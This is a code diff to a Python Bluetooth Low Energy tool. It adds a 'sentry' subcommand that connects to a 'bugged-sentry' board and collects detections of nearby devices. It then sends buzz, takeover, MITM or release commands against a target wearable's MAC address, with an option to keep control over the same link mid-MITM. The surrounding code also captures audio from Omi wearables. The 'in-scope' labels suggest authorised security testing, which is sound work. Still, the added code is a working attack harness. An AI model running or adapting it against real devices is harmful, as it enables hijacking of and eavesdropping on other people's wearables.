@@ -204,6 +204,79 @@ async def cmd_poke(args):
         print(f"[victim] poke error: {e}")
 
 
+SENTRY_SVC = "b0dd1e55-0001-4b7a-9c3e-0f1a2b3c4d5e"
+SENTRY_DET = "b0dd1e55-0002-4b7a-9c3e-0f1a2b3c4d5e"
+SENTRY_CMD = "b0dd1e55-0003-4b7a-9c3e-0f1a2b3c4d5e"
+
+async def cmd_sentry(args):
+    """Exercise the bugged-sentry board exactly as the Web Bluetooth page does:
+    connect, subscribe to detections, then write a buzz/takeover command for a
+    chosen in-scope target. Proves the firmware command path independent of the
+    browser."""
+    import json as _json
+    print(f"[victim] scanning for 'bugged-sentry' {args.scan_secs:.0f}s ...")
+    devs = await BleakScanner.discover(timeout=args.scan_secs, return_adv=True)
+    dev = None
+    for d, adv in devs.values():
+        nm = (adv.local_name or d.name or "")
+        if nm == "bugged-sentry" or SENTRY_SVC in [u.lower() for u in (adv.service_uuids or [])]:
+            dev = d; print(f"[victim] found sentry {d.address} rssi={adv.rssi}"); break
+    if dev is None:
+        print("[victim] bugged-sentry not found (advertising?)"); return
+    seen = []
+    def on_det(_c, data):
+        try:
+            r = _json.loads(bytes(data).decode()); seen.append(r)
+            print(f"[victim] detection: {r}")
+        except Exception as e:
+            print("[victim] det parse note:", e)
+    try:
+        async with BleakClient(dev, timeout=20.0) as client:
+            print(f"[victim] CONNECTED to sentry {dev.address}; subscribing to detections")
+            await client.start_notify(SENTRY_DET, on_det)
+            await asyncio.sleep(args.secs)
+            if getattr(args, "action", "buzz") == "release":
+                print("[victim] writing RELEASE")
+                await client.write_gatt_char(SENTRY_CMD, bytes([0x04]), response=True)
+                await asyncio.sleep(3); return
+            target = args.target
+            if not target:
+                inscope = [d for d in seen if str(d.get("scope", "")).startswith("in-scope")]
+                if inscope:
+                    target = inscope[-1]["addr"]
+            if not target:
+                print("[victim] no in-scope target to buzz; pass --target <MAC>"); return
+            import re as _re
+            m = _re.search(r"([0-9A-Fa-f]{2}(:[0-9A-Fa-f]{2}){5})", target)
+            octets = [int(x, 16) for x in m.group(1).split(":")]
+            le = bytes(reversed(octets))
+            typ = 0 if "public" in target.lower() else 1   # wearables use random addrs
+            op = {"buzz":0x01,"takeover":0x03,"mitm":0x05}.get(getattr(args,"action","buzz"),0x01)
+            cmd = bytes([op, typ]) + le
+            if getattr(args,"action","buzz")=="release":
+                cmd=bytes([0x04]); print("[victim] writing RELEASE")
+            else:
+                print(f"[victim] writing {args.action.upper()} for {target} -> {cmd.hex()}")
+            await client.write_gatt_char(SENTRY_CMD, cmd, response=True)
+            print("[victim] command written; watch the board log for occupy+buzz")
+            await asyncio.sleep(5)
+            then = getattr(args, "then", None)
+            if then:
+                await asyncio.sleep(getattr(args, "then_after", 5.0))
+                if not client.is_connected:
+                    print("[victim] control connection DROPPED before --then (lost control)"); return
+                if then == "release":
+                    tcmd = bytes([0x04]); print("[victim] (same held connection) RELEASE during MITM")
+                else:
+                    top = {"buzz":0x01,"takeover":0x03,"mitm":0x05}.get(then,0x01)
+                    tcmd = bytes([top, typ]) + le; print(f"[victim] (same held connection) {then.upper()} during MITM")
+                await client.write_gatt_char(SENTRY_CMD, tcmd, response=True)
+                print("[victim] 2nd command written on the still-open control link")
+                await asyncio.sleep(3)
+    except Exception as e:
+        print(f"[victim] sentry error: {e}")
+
+
 async def cmd_scanall(args):
     print(f"[victim] broad scan {args.scan_secs:.0f}s (all named devices) ...")
     devs = await BleakScanner.discover(timeout=args.scan_secs, return_adv=True)
@@ -242,6 +315,15 @@ def main():
     s.add_argument("--char", default="ledDim", help="micGain|ledDim|mute or a full UUID")
     s.add_argument("--value", default="10", help="hex byte(s) to write, e.g. 10")
     s.set_defaults(fn=cmd_poke)
+    s = sub.add_parser("sentry")
+    s.add_argument("--secs", type=float, default=8.0, help="collect detections for N s before buzzing")
+    s.add_argument("--target", default=None, help="target MAC (default: last in-scope detection)")
+    s.add_argument("--action", default="buzz", choices=["buzz","takeover","mitm","release"])
+    s.add_argument("--then", default=None, choices=["buzz","takeover","mitm","release"],
+                   help="a 2nd command on the SAME held connection (proves control is kept mid-MITM)")
+    s.add_argument("--then-after", dest="then_after", type=float, default=5.0,
+                   help="seconds to hold before the --then command")
+    s.set_defaults(fn=cmd_sentry)
     s = sub.add_parser("capture"); s.add_argument("--secs", type=float, default=15.0)
     s.add_argument("--audio-uuid", dest="audio_uuid", default=None, help="audio notify char UUID (default = Omi 19b10001)")
     s.add_argument("--codec-uuid", dest="codec_uuid", default=None, help="codec read char UUID (default = Omi 19b10002)")
